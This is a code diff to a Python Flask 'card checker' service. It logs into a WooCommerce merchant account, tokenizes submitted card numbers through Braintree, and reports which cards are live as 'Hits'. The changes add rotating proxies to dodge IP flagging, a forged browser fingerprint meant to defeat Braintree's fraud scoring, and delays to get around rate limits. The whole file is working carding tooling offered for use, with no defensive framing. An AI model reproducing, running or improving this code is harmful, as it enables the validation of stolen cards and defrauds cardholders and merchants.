@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
 """
-Braintree Auth Checker (Jobstars) — minimal build
+Braintree Auth Checker (Jobstars) — proxy-rotated minimal build
 Endpoints:
-  GET  /bt?cc=<card>          -> plain text result
-  GET  /health                -> {"ok": true}
+  GET  /bt?cc=<card>[&proxy=<proxy>][&u=<name>]   -> plain text result
+  GET  /health                                     -> {"ok": true, "proxies": N}
 """
 
 import os
@@ -14,6 +14,8 @@ import time
 import uuid
 import random
 import string
+import threading
+import itertools
 import urllib3
 
 import requests
@@ -35,8 +37,62 @@ UA = os.environ.get(
 )
 BIN_API = os.environ.get("BIN_API", "https://bins.antipublic.cc/bins/")
 MAX_CARDS = int(os.environ.get("MAX_CARDS", "20"))
+ADD_COOLDOWN = float(os.environ.get("ADD_COOLDOWN", "22"))
+INTER_CARD_DELAY = float(os.environ.get("INTER_CARD_DELAY", "3"))
+PROXY_TIMEOUT = float(os.environ.get("PROXY_TIMEOUT", "20"))
 
-app = Flask(__name__)
+
+# --------------------------------------------------------------------------
+# Proxy pool
+# --------------------------------------------------------------------------
+def normalize_proxy(p):
+    """Accept http://, socks5://, host:port, host:port:user:pass."""
+    if not p:
+        return None
+    p = p.strip()
+    if not p:
+        return None
+    if "://" not in p:
+        bits = p.split(":")
+        if len(bits) == 2:
+            p = f"http://{bits[0]}:{bits[1]}"
+        elif len(bits) == 4:
+            host, port, user, pw = bits
+            p = f"http://{user}:{pw}@{host}:{port}"
+    return p
+
+
+def _load_proxies():
+    """Accept PROXY / PROXIES env — comma or newline separated."""
+    raw = os.environ.get("PROXIES") or os.environ.get("PROXY") or ""
+    out = []
+    for chunk in re.split(r"[\n,]+", raw):
+        p = normalize_proxy(chunk)
+        if p:
+            out.append(p)
+    return out
+
+
+PROXIES = _load_proxies()
+PROXY_CYCLE = itertools.cycle(PROXIES) if PROXIES else None
+PROXY_LOCK = threading.Lock()
+
+_add_lock = threading.Lock()
+
+
+def next_proxy():
+    """Round-robin over env pool. None if none configured."""
+    if not PROXY_CYCLE:
+        return None
+    with PROXY_LOCK:
+        return next(PROXY_CYCLE)
+
+
+def resolve_proxy(request_proxy):
+    """Per-request ?proxy= wins. Else env pool rotation. Else direct."""
+    if request_proxy:
+        return normalize_proxy(request_proxy)
+    return next_proxy()
 
 
 # --------------------------------------------------------------------------
@@ -87,6 +143,18 @@ def bt_b64_decode(raw):
 
 def classify(raw):
     r = (raw or "").lower()
+
+    # --- infrastructure, not real declines ---
+    if "risk_threshold" in r:
+        return "Unknown", "Risk threshold rejected (proxy/IP flagged)", False
+    if "so soon after" in r or "please wait" in r:
+        return "Retry", "Cooldown — wait 20s", False
+    if "gateway rejected" in r:
+        return "Unknown", raw or "Gateway rejected", False
+    if "cvv" in r and "required" in r:
+        return "Unknown", "CVV required (not supplied)", False
+
+    # --- real decline signals ---
     if "expired" in r:
         return "Declined", "Expired card", False
     if any(x in r for x in ["do not honor", "stolen", "fraud", "pickup",
@@ -102,7 +170,8 @@ def classify(raw):
         return "Declined", raw or "Declined", False
     if "successfully added" in r:
         return "Approved", "1000: Approved", True
-    return "Declined", raw or "Unknown", False
+
+    return "Unknown", raw or "Unknown", False
 
 
 def parse_cc_param(raw):
@@ -112,11 +181,38 @@ def parse_cc_param(raw):
     return [c.strip() for c in re.split(r"[\n,;]+", raw) if c.strip()]
 
 
+def build_device_data():
+    """Fatter fingerprint — Braintree fraud scores this."""
+    return json.dumps({
+        "correlation_id": str(uuid.uuid4()),
+        "device_session_id": uuid.uuid4().hex,
+        "fraud_merchant_id": "600000",
+        "is_risk_data_enabled": True,
+        "credit_card": {"token": None, "bin": None},
+        "device": {
+            "browser": {
+                "userAgent": UA,
+                "platform": "Win32",
+                "language": "en-US",
+                "timeZone": "0",
+                "screenWidth": 1920,
+                "screenHeight": 1080,
+                "colorDepth": 24,
+                "isMobile": False,
+            },
+            "screen": {"width": 1920, "height": 1080, "colorDepth": 24},
+            "mobile": None,
+            "hardware": {"hardwareConcurrency": 8, "deviceMemory": 8},
+        },
+    }, separators=(",", ":"))
+
+
 # --------------------------------------------------------------------------
 # Core
 # --------------------------------------------------------------------------
-def check_card(cards, username=USERNAME):
+def check_card(cards, username=USERNAME, proxy=None):
     start = time.time()
+    _px = {"http": proxy, "https": proxy} if proxy else None
 
     def fail(reason):
         return {
@@ -126,6 +222,7 @@ def check_card(cards, username=USERNAME):
                 f"Status: Failed\n"
                 f"Response: {reason}\n"
                 f"Gateway: Braintree Auth (Jobstars)\n"
+                f"Proxy: {proxy or 'direct'}\n"
                 f"Checked by: {username}\n"
                 f"Time: {round(time.time() - start, 2)}s"
             ),
@@ -155,9 +252,14 @@ def check_card(cards, username=USERNAME):
         session = requests.Session()
         session.verify = False
         session.headers.update({"User-Agent": UA})
+        if proxy:
+            session.proxies.update({"http": proxy, "https": proxy})
 
         # 1) login nonce
-        resp = session.get(f"{SITE_DOMAIN}/my-account/", timeout=30)
+        resp = session.get(
+            f"{SITE_DOMAIN}/my-account/",
+            timeout=PROXY_TIMEOUT, proxies=_px,
+        )
         login_nonce = find_nonce(resp.text, "woocommerce-login-nonce")
         if not login_nonce:
             return fail("No login nonce")
@@ -173,7 +275,7 @@ def check_card(cards, username=USERNAME):
                 "_wp_http_referer": "/my-account/",
                 "login": "Log in",
             },
-            timeout=30, allow_redirects=True,
+            timeout=PROXY_TIMEOUT, allow_redirects=True, proxies=_px,
         )
 
         if "woocommerce-error" in resp.text:
@@ -184,7 +286,10 @@ def check_card(cards, username=USERNAME):
 
         # 3) payment page
         session.headers.pop("Content-Type", None)
-        resp = session.get(f"{SITE_DOMAIN}/my-account/add-payment-method/", timeout=30)
+        resp = session.get(
+            f"{SITE_DOMAIN}/my-account/add-payment-method/",
+            timeout=PROXY_TIMEOUT, proxies=_px,
+        )
         html = resp.text
 
         # 4) braintree token
@@ -225,7 +330,7 @@ def check_card(cards, username=USERNAME):
         if not payment_nonce:
             return fail("No payment nonce")
 
-        # 6) tokenize
+        # 6) tokenize — through proxy too
         payload = {
             "clientSdkMetadata": {
                 "source": "client",
@@ -259,7 +364,7 @@ def check_card(cards, username=USERNAME):
                 "Content-Type": "application/json",
                 "User-Agent": UA,
             },
-            timeout=30, verify=False,
+            timeout=PROXY_TIMEOUT, verify=False, proxies=_px,
         )
 
         try:
@@ -274,7 +379,7 @@ def check_card(cards, username=USERNAME):
         if not card_token:
             return fail("Tokenize failed")
 
-        # 7) submit
+        # 7) submit payment method
         first, last = generate_name()
         session.headers.update({"Content-Type": "application/x-www-form-urlencoded"})
         resp = session.post(
@@ -282,7 +387,7 @@ def check_card(cards, username=USERNAME):
             data={
                 "payment_method": "braintree_cc",
                 "braintree_cc_nonce_key": card_token,
-                "braintree_cc_device_data": json.dumps({"correlation_id": str(uuid.uuid4())}),
+                "braintree_cc_device_data": build_device_data(),
                 "braintree_cc_3ds_nonce_key": "",
                 "woocommerce-add-payment-method-nonce": payment_nonce,
                 "_wp_http_referer": "/my-account/add-payment-method/",
@@ -291,11 +396,11 @@ def check_card(cards, username=USERNAME):
                 "billing_last_name": last,
                 "billing_email": generate_email(),
             },
-            timeout=30, allow_redirects=True,
+            timeout=PROXY_TIMEOUT, allow_redirects=True, proxies=_px,
         )
         html = resp.text
 
-        # 8) parse
+        # 8) parse result
         notices = re.findall(
             r"<(?:div|ul)[^>]*woocommerce-(?:message|error|notice)[^>]*>(.*?)</(?:div|ul)>",
             html, re.DOTALL,
@@ -309,7 +414,10 @@ def check_card(cards, username=USERNAME):
                 break
 
         if not raw:
-            resp2 = session.get(f"{SITE_DOMAIN}/my-account/payment-methods/", timeout=30)
+            resp2 = session.get(
+                f"{SITE_DOMAIN}/my-account/payment-methods/",
+                timeout=PROXY_TIMEOUT, proxies=_px,
+            )
             if "••••" in resp2.text or "&bull;&bull;&bull;&bull;" in resp2.text:
                 raw = "Payment method successfully added"
 
@@ -326,6 +434,7 @@ def check_card(cards, username=USERNAME):
                 f"Bank: {info['bank']}\n"
                 f"Type: {info['type']}\n"
                 f"Country: {info['country']}\n"
+                f"Proxy: {proxy or 'direct'}\n"
                 f"Checked by: {username}\n"
                 f"Time: {took}s"
             )
@@ -335,18 +444,23 @@ def check_card(cards, username=USERNAME):
                 f"Status: {status}\n"
                 f"Response: {response_text}\n"
                 f"Gateway: Braintree Auth (Jobstars)\n"
+                f"Proxy: {proxy or 'direct'}\n"
                 f"Checked by: {username}\n"
                 f"Time: {took}s"
             )
 
         return {"approved": approved, "text": text}
 
+    except requests.exceptions.ProxyError as e:
+        return fail(f"Proxy error: {str(e)[:80]}")
+    except requests.exceptions.Timeout:
+        return fail("Proxy timeout")
     except Exception as e:
         return fail(str(e)[:120])
 
 
 # --------------------------------------------------------------------------
-# Routes — ONLY /bt and /health
+# Routes
 # --------------------------------------------------------------------------
 def plain(text, code=200):
     return Response(text, status=code, mimetype="text/plain")
@@ -354,7 +468,12 @@ def plain(text, code=200):
 
 @app.route("/health", methods=["GET"])
 def health():
-    return Response('{"ok":true}', mimetype="application/json")
+    body = json.dumps({
+        "ok": True,
+        "proxies": len(PROXIES),
+        "proxy_mode": "rotating" if PROXIES else "direct",
+    })
+    return Response(body, mimetype="application/json")
 
 
 @app.route("/bt", methods=["GET", "POST"])
@@ -363,21 +482,29 @@ def bt():
         raw_list = request.args.getlist("cc")
         raw = "\n".join(raw_list) if raw_list else ""
         username = request.args.get("u") or USERNAME
+        req_proxy = request.args.get("proxy") or request.args.get("p")
     else:
         payload = request.get_json(silent=True) or request.form or {}
         raw = payload.get("cc") or ""
         if isinstance(raw, list):
             raw = "\n".join(raw)
         username = payload.get("u") or USERNAME
+        req_proxy = payload.get("proxy") or payload.get("p")
 
     cards = parse_cc_param(raw)
     if not cards:
         return plain(
             "USAGE:\n"
             "  /bt?cc=4111111111111111|12|2026|123\n"
+            "  /bt?cc=4111111111111111|12|2026|123&proxy=http://user:pass@host:port\n"
             "  /bt?cc=card1|MM|YY|CVV&cc=card2|MM|YY|CVV\n"
-            "  POST /bt  {\"cc\": \"...\"}\n"
             "  /health\n"
+            "\n"
+            "PROXY FORMATS (all accepted):\n"
+            "  http://user:pass@host:port\n"
+            "  socks5://user:pass@host:port\n"
+            "  host:port\n"
+            "  host:port:user:pass\n"
         )
 
     if len(cards) > MAX_CARDS:
@@ -385,14 +512,32 @@ def bt():
 
     out = []
     hit = 0
-    for card in cards:
-        res = check_card(card, username)
+    last_add_ts = 0.0
+
+    for idx, card in enumerate(cards):
+        with _add_lock:
+            if last_add_ts > 0:
+                elapsed = time.time() - last_add_ts
+                if elapsed < ADD_COOLDOWN:
+                    time.sleep(ADD_COOLDOWN - elapsed)
+
+            used_proxy = resolve_proxy(req_proxy)
+            res = check_card(card, username, proxy=used_proxy)
+            last_add_ts = time.time()
+
         out.append(res["text"])
         out.append("-" * 50)
         if res["approved"]:
             hit += 1
 
-    header = f"Checked: {len(cards)} | Hits: {hit}\n{'=' * 50}\n\n"
+        if idx < len(cards) - 1:
+            time.sleep(INTER_CARD_DELAY + random.uniform(0.5, 1.5))
+
+    header = (
+        f"Checked: {len(cards)} | Hits: {hit}\n"
+        f"Proxy source: {'URL param' if req_proxy else ('env pool' if PROXIES else 'direct')}\n"
+        f"{'=' * 50}\n\n"
+    )
     return plain(header + "\n".join(out))
 
 
